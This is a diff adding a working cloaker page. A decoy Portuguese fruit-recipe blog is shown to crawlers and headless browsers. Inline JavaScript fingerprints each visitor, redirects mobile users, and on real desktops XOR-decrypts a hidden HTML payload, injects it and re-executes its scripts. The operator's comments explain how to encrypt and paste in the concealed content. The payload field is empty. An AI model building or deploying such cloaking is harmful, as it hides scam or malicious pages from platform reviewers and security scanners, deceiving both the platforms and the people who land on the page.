@@ -1,0 +1,432 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Blog de Receitas e Dicas</title>
+  <meta name="description" content="Dicas, receitas e novidades do dia a dia.">
+  <meta property="og:title" content="Blog de Receitas e Dicas">
+  <meta property="og:description" content="Confira nossas dicas e receitas fresquinhas!">
+  <meta property="og:type" content="website">
+
+  <style>
+    /* ── DECOY STYLES ── */
+    *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+    body {
+      font-family: 'Georgia', serif;
+      background: #f9f7f2;
+      color: #333;
+      line-height: 1.8;
+    }
+    #decoy { display: none; }
+    #payload { display: none; }
+
+    .blog-header {
+      background: #2d6a2d;
+      color: #fff;
+      padding: 28px 20px;
+      text-align: center;
+    }
+    .blog-header h1 { font-size: 1.8rem; letter-spacing: 1px; }
+    .blog-header p  { font-size: 0.95rem; opacity: 0.85; margin-top: 6px; }
+
+    .blog-nav {
+      background: #245224;
+      padding: 10px 20px;
+      display: flex;
+      gap: 20px;
+      justify-content: center;
+      flex-wrap: wrap;
+    }
+    .blog-nav a {
+      color: #cde8cd;
+      text-decoration: none;
+      font-size: 0.9rem;
+      font-family: Arial, sans-serif;
+    }
+    .blog-nav a:hover { color: #fff; }
+
+    .blog-container {
+      max-width: 720px;
+      margin: 30px auto;
+      padding: 0 16px;
+    }
+
+    article.post {
+      background: #fff;
+      border-radius: 6px;
+      margin-bottom: 28px;
+      overflow: hidden;
+      box-shadow: 0 1px 4px rgba(0,0,0,0.08);
+    }
+    article.post .post-img {
+      width: 100%;
+      height: 180px;
+      background: linear-gradient(135deg, #a8d5a2 0%, #5a9e5a 100%);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-size: 3rem;
+    }
+    article.post .post-body { padding: 20px; }
+    article.post .post-category {
+      font-size: 0.75rem;
+      font-family: Arial, sans-serif;
+      text-transform: uppercase;
+      letter-spacing: 1px;
+      color: #2d6a2d;
+      font-weight: bold;
+    }
+    article.post h2 {
+      font-size: 1.25rem;
+      margin: 8px 0 10px;
+      color: #1a1a1a;
+    }
+    article.post p {
+      font-size: 0.95rem;
+      color: #555;
+    }
+    article.post .post-meta {
+      font-size: 0.8rem;
+      color: #999;
+      font-family: Arial, sans-serif;
+      margin-top: 14px;
+    }
+    article.post .read-more {
+      display: inline-block;
+      margin-top: 12px;
+      padding: 7px 16px;
+      background: #2d6a2d;
+      color: #fff;
+      border-radius: 4px;
+      font-size: 0.85rem;
+      font-family: Arial, sans-serif;
+      text-decoration: none;
+    }
+
+    .blog-sidebar {
+      background: #fff;
+      border-radius: 6px;
+      padding: 20px;
+      margin-bottom: 28px;
+      box-shadow: 0 1px 4px rgba(0,0,0,0.08);
+    }
+    .blog-sidebar h3 {
+      font-size: 1rem;
+      color: #2d6a2d;
+      margin-bottom: 12px;
+      padding-bottom: 8px;
+      border-bottom: 2px solid #e0ede0;
+    }
+    .blog-sidebar ul { list-style: none; }
+    .blog-sidebar ul li {
+      padding: 6px 0;
+      border-bottom: 1px solid #f0f0f0;
+      font-size: 0.9rem;
+    }
+    .blog-sidebar ul li:last-child { border-bottom: none; }
+
+    .blog-footer {
+      background: #2d6a2d;
+      color: #cde8cd;
+      text-align: center;
+      padding: 20px;
+      font-size: 0.85rem;
+      font-family: Arial, sans-serif;
+    }
+  </style>
+</head>
+<body>
+
+<!-- ══════════════════════════════════════════
+     DECOY — visível apenas para bots/crawlers
+     e desktop não autenticado
+══════════════════════════════════════════ -->
+<div id="decoy">
+
+  <header class="blog-header">
+    <h1>🌿 Blog Sabor da Terra</h1>
+    <p>Receitas, dicas e tudo sobre alimentação saudável</p>
+  </header>
+
+  <nav class="blog-nav">
+    <a href="#">Início</a>
+    <a href="#">Receitas</a>
+    <a href="#">Frutas</a>
+    <a href="#">Dicas</a>
+    <a href="#">Contato</a>
+  </nav>
+
+  <div class="blog-container">
+
+    <article class="post">
+      <div class="post-img">🍓</div>
+      <div class="post-body">
+        <span class="post-category">Receitas</span>
+        <h2>Salada de Frutas Especial com Mel e Hortelã</h2>
+        <p>Uma combinação refrescante e nutritiva perfeita para o verão. Aprenda a preparar essa delícia em menos de 10 minutos com ingredientes frescos e acessíveis.</p>
+        <div class="post-meta">📅 12 de junho de 2025 &nbsp;·&nbsp; 👤 Ana Rodrigues</div>
+        <a href="#" class="read-more">Ler mais</a>
+      </div>
+    </article>
+
+    <article class="post">
+      <div class="post-img" style="background:linear-gradient(135deg,#ffe0a2,#f5a623)">🍌</div>
+      <div class="post-body">
+        <span class="post-category">Dicas</span>
+        <h2>Como Escolher Frutas Frescas no Mercado</h2>
+        <p>Saiba quais sinais indicam que uma fruta está no ponto ideal de maturação. Dicas práticas que economizam dinheiro e evitam desperdício.</p>
+        <div class="post-meta">📅 8 de junho de 2025 &nbsp;·&nbsp; 👤 Carlos Mendes</div>
+        <a href="#" class="read-more">Ler mais</a>
+      </div>
+    </article>
+
+    <article class="post">
+      <div class="post-img" style="background:linear-gradient(135deg,#c8a2c8,#8b4b8b)">🍇</div>
+      <div class="post-body">
+        <span class="post-category">Saúde</span>
+        <h2>Benefícios de Comer Frutas Todos os Dias</h2>
+        <p>O consumo regular de frutas reduz o risco de doenças cardiovasculares, fortalece a imunidade e melhora o humor. Veja quais são as mais indicadas.</p>
+        <div class="post-meta">📅 3 de junho de 2025 &nbsp;·&nbsp; 👤 Dra. Mariana Costa</div>
+        <a href="#" class="read-more">Ler mais</a>
+      </div>
+    </article>
+
+    <div class="blog-sidebar">
+      <h3>Frutas da Estação</h3>
+      <ul>
+        <li>🍉 Melancia — rica em água e licopeno</li>
+        <li>🥭 Manga — fonte de vitamina A e C</li>
+        <li>🍍 Abacaxi — anti-inflamatório natural</li>
+        <li>🍈 Melão — levíssimo e hidratante</li>
+        <li>🫐 Mirtilo — poderoso antioxidante</li>
+      </ul>
+    </div>
+
+    <div class="blog-sidebar">
+      <h3>Posts Recentes</h3>
+      <ul>
+        <li>Como fazer vitamina de mamão sem leite</li>
+        <li>5 receitas com banana que você não conhecia</li>
+        <li>Frutas que ajudam a dormir melhor</li>
+        <li>Smoothie de morango e chia para o café</li>
+      </ul>
+    </div>
+
+  </div>
+
+  <footer class="blog-footer">
+    <p>© 2025 Blog Sabor da Terra · Todos os direitos reservados</p>
+    <p style="margin-top:6px;opacity:0.7">contato@sabordaterra.com.br</p>
+  </footer>
+
+</div><!-- /decoy -->
+
+
+<!-- ══════════════════════════════════════════
+     PAYLOAD — injetado via JS só pra desktop
+     real após decrypt
+══════════════════════════════════════════ -->
+<div id="payload"></div>
+
+
+<!-- ══════════════════════════════════════════
+     CLOAKER — tudo inline, zero dependências
+══════════════════════════════════════════ -->
+<script>
+(function () {
+  'use strict';
+
+  /* ─── CONFIGURAÇÃO ─────────────────────────────
+     Troque MOBILE_REDIRECT pela URL de destino mobile
+     e cole o output do encrypt.js em PAYLOAD_B64
+  ──────────────────────────────────────────────── */
+  var MOBILE_REDIRECT = 'https://www.google.com';
+
+  /*
+    PAYLOAD_B64: cole aqui o base64 gerado pelo snippet
+    de encrypt abaixo. Enquanto vazio, desktop vê o decoy.
+    Para gerar:
+      1. Abra o console do browser (F12)
+      2. Cole a função encryptHTML abaixo
+      3. Chame: encryptHTML('<seu html completo aqui>')
+      4. Copie o resultado e cole em PAYLOAD_B64
+  */
+  var PAYLOAD_B64 = '';
+
+  /* ─── BOT / ENVIRONMENT DETECTION ─────────────── */
+
+  function isCrawler() {
+    var ua = (navigator.userAgent || '').toLowerCase();
+    var sigs = [
+      'facebookexternalhit','facebot','facebookbot',
+      'linkedinbot','twitterbot','googlebot','bingbot',
+      'slurp','duckduckbot','ia_archiver','ahrefsbot',
+      'semrushbot','mj12bot','yandexbot','sogou','exabot',
+      'baiduspider','rogerbot','dotbot','screaming frog'
+    ];
+    return sigs.some(function (s) { return ua.indexOf(s) !== -1; });
+  }
+
+  function isHeadless() {
+    if (navigator.webdriver === true) return true;
+    if (/HeadlessChrome|PhantomJS|Nightmare/i.test(navigator.userAgent)) return true;
+    // plugins vazios + sem touch = headless
+    if (navigator.plugins && navigator.plugins.length === 0 && navigator.maxTouchPoints === 0) return true;
+    return false;
+  }
+
+  function hasWebGL() {
+    try {
+      var c = document.createElement('canvas');
+      var gl = c.getContext('webgl') || c.getContext('experimental-webgl');
+      return !!gl;
+    } catch (e) { return false; }
+  }
+
+  function hasCanvasFingerprint() {
+    try {
+      var c = document.createElement('canvas');
+      var ctx = c.getContext('2d');
+      ctx.fillStyle = '#f60';
+      ctx.fillRect(10, 10, 40, 40);
+      ctx.fillStyle = '#069';
+      ctx.font = '14px Arial';
+      ctx.fillText('cloaker', 2, 50);
+      return c.toDataURL().length > 100;
+    } catch (e) { return false; }
+  }
+
+  function isMobile() {
+    var ua = navigator.userAgent || '';
+    var mobileUA = /android|iphone|ipad|ipod|blackberry|iemobile|opera mini|mobile/i.test(ua);
+    var touchPoints = navigator.maxTouchPoints > 0;
+    var screenWidth = window.screen.width < 900;
+    return mobileUA && touchPoints && screenWidth;
+  }
+
+  function isRealUser() {
+    return !isCrawler() && !isHeadless() && hasWebGL() && hasCanvasFingerprint();
+  }
+
+  /* ─── DECRYPT ───────────────────────────────────
+     XOR + base64. Mesma lógica do encrypt abaixo.
+  ─────────────────────────────────────────────── */
+  function decrypt(b64) {
+    var raw = atob(b64);
+    var bytes = [];
+    for (var i = 0; i < raw.length; i++) {
+      bytes.push(raw.charCodeAt(i) & 255);
+    }
+    var keyLen = bytes[0];
+    var key    = bytes.slice(1, 1 + keyLen);
+    var enc    = bytes.slice(1 + keyLen);
+    var dec    = enc.map(function (b, i) { return b ^ key[i % keyLen]; });
+    var str = '';
+    for (var j = 0; j < dec.length; j++) {
+      str += String.fromCharCode(dec[j] & 255);
+    }
+    return decodeURIComponent(escape(str));
+  }
+
+  /* ─── INJECT HTML + RE-EXECUTE SCRIPTS ──────── */
+  function injectPayload(html) {
+    var wrap = document.getElementById('payload');
+    if (!wrap) return;
+    wrap.innerHTML = html;
+    wrap.style.display = 'block';
+    // re-executa scripts injetados via innerHTML (não rodam automaticamente)
+    var scripts = wrap.querySelectorAll('script');
+    scripts.forEach(function (s) {
+      var ns = document.createElement('script');
+      if (s.src) {
+        ns.src   = s.src;
+        ns.async = s.async;
+        ns.defer = s.defer;
+      } else {
+        ns.textContent = s.textContent;
+      }
+      document.head.appendChild(ns);
+      s.parentNode.removeChild(s);
+    });
+  }
+
+  /* ─── SHOW DECOY ──────────────────────────────── */
+  function showDecoy() {
+    var d = document.getElementById('decoy');
+    if (d) d.style.display = 'block';
+  }
+
+  /* ─── ROTEAMENTO PRINCIPAL ─────────────────────
+     bot/crawler  → decoy
+     mobile real  → redirect MOBILE_REDIRECT
+     desktop real → decrypt + inject payload
+                    (se PAYLOAD_B64 vazio → decoy)
+  ──────────────────────────────────────────────── */
+  function route() {
+    if (!isRealUser()) {
+      showDecoy();
+      return;
+    }
+
+    if (isMobile()) {
+      window.location.replace(MOBILE_REDIRECT);
+      return;
+    }
+
+    // desktop real
+    if (PAYLOAD_B64 && PAYLOAD_B64.length > 10) {
+      try {
+        var html = decrypt(PAYLOAD_B64);
+        injectPayload(html);
+      } catch (e) {
+        showDecoy();
+      }
+    } else {
+      // sem payload configurado → decoy
+      showDecoy();
+    }
+  }
+
+  // dispara imediatamente — mobile redireciona direto sem esperar toque
+  // desktop aguarda pequeno delay pra canvas fingerprint resolver
+  setTimeout(route, 350);
+
+})();
+</script>
+
+
+<!-- ══════════════════════════════════════════
+     ENCRYPT HELPER
+     Use o console do browser pra gerar o PAYLOAD_B64
+     do seu site de frutas:
+
+     1. F12 → Console
+     2. Cole a função abaixo
+     3. encryptHTML(document.documentElement.outerHTML)
+        ou passe a string do HTML como argumento
+     4. Copie o resultado
+     5. Cole em PAYLOAD_B64 no script acima
+     6. Remova este bloco do HTML final
+
+function encryptHTML(html) {
+  var KEY_LEN = 32;
+  var key = Array.from({length: KEY_LEN}, function() {
+    return Math.floor(Math.random() * 256);
+  });
+  var raw = unescape(encodeURIComponent(html));
+  var enc = [];
+  for (var i = 0; i < raw.length; i++) {
+    enc.push((raw.charCodeAt(i) & 255) ^ key[i % KEY_LEN]);
+  }
+  var blob = [KEY_LEN].concat(key).concat(enc);
+  var b64 = btoa(String.fromCharCode.apply(null, blob));
+  console.log('PAYLOAD_B64 gerado (' + b64.length + ' chars):');
+  console.log(b64);
+  return b64;
+}
+
+══════════════════════════════════════════ -->
+
+</body>
+</html>
